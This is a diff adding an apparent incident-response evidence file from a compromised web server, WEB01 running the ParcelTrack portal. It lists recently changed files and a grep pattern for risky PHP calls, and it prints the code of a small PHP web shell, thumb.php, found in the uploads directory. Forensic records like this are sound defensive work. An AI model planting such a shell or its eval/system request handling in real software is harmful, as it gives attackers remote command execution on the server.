@@ -1,0 +1,25 @@
+# Web-root and upload-directory state on WEB01 (captured 2026-12-14T09:30Z)
+# DocumentRoot = /var/www/html  (ParcelTrack portal)
+
+### find /var/www/html -name '*.php' -newermt '2026-12-10' -printf '%TY-%Tm-%TdT%TH:%TMZ %p\n'
+2026-12-11T03:14Z /var/www/html/uploads/thumb.php     # <-- uploaded during intrusion; NOT part of the app
+
+### ls -la /var/www/html/uploads/
+# The uploads dir is where customers attach parcel photos. It should contain ONLY images.
+-rw-r--r-- 1 www-data www-data  41213 Dec 09 11:02 parcel_8843.jpg
+-rw-r--r-- 1 www-data www-data  38770 Dec 10 15:40 parcel_8844.jpg
+-rw-r--r-- 1 www-data www-data   1902 Dec 11 03:14 thumb.php          # <-- web shell
+
+### grep -RilE 'eval\(|base64_decode|system\(|passthru|\$_(GET|POST|REQUEST)\[' /var/www/html
+/var/www/html/uploads/thumb.php
+
+### head -c 400 /var/www/html/uploads/thumb.php
+<?php
+// thumb.php - minimal PHP web shell (initial-access foothold on WEB01)
+if (isset($_REQUEST['c'])) { @system($_REQUEST['c']); }
+if (isset($_REQUEST['x'])) { @eval(base64_decode($_REQUEST['x'])); }
+?>
+
+# This web shell is the attacker's INITIAL foothold (interactive RCE as www-data). It was placed via the
+# ParcelTrack file-upload flaw (see 18_app_and_patch_state.txt). Legitimate ParcelTrack code lives under
+# /var/www/html/{index.php,app/,vendor/}; no part of the app writes .php files into uploads/.
